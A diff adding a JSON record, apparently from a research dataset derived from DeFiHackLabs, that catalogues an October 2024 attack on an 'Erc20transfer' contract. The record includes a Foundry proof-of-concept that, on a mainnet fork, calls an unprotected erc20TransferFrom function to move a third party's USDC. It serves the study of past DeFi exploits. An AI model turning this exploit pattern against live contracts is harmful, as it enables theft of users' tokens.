@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20241001_erc20transfe",
+  "slug": "erc20transfer_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Erc20transfer",
+  "attack_date": "2024-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [
+    "tokentransfer"
+  ],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0x43dc865e916914fd93540461fde124484fbf8faa#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : $14,773.35\n// Attacker : https://etherscan.io/address/0xfde0d1575ed8e06fbf36256bcdfa1f359281455a\n// Attack Contract : https://etherscan.io/address/0x6980a47bee930a4584b09ee79ebe46484fbdbdd0\n// Vulnerable Contract : https://etherscan.io/address/0x43dc865e916914fd93540461fde124484fbf8faa\n// Attack Tx : https://etherscan.io/tx/0x7f2540af4a1f7b0172a46f5539ebf943dd5418422e4faa8150d3ae5337e92172\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x43dc865e916914fd93540461fde124484fbf8faa#code\n\n// @Analysis\n// Post-mortem : https://x.com/d23e_AG/status/1849064161017225645\n// Twitter Guy : https://x.com/d23e_AG/status/1849064161017225645\n// Hacking God : https://x.com/d23e_AG/status/1849064161017225645\npragma solidity ^0.8.0;\n\ninterface I {\n    function erc20TransferFrom(address, address, address, uint256) external;\n}\n\ncontract Erc20transfer is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 21_019_771;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;\n    }\n\n    function testExploit() public balanceLog {\n        I(0x43Dc865E916914FD93540461FdE124484FBf8fAa).erc20TransferFrom(\n            0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48, address(this), 0x3DADf003AFCC96d404041D8aE711B94F8C68c6a5, 0\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-10/Erc20transfer_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/d23e_AG/status/1849064161017225645"
+    ]
+  }
+}
